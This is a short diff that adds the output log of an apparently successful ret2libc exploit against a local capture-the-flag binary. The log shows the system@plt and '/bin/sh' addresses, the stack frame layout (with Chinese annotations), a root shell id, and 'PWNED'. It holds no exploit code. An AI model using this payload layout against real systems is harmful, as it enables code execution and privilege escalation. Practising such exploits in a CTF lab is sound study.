@@ -1,0 +1,10 @@
+[*] system@plt = 0x8048460, "/bin/sh" = 0x8048720
+[*] 栈帧：[system@plt][0xdeadbeef][/bin/sh]
+[x] Starting local process '/work/challenges/ret2libc1/ret2libc1'
+[+] Starting local process '/work/challenges/ret2libc1/ret2libc1': pid 8
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2libc1/ret2libc1' (pid 8)
+[✓] shell 取证成功
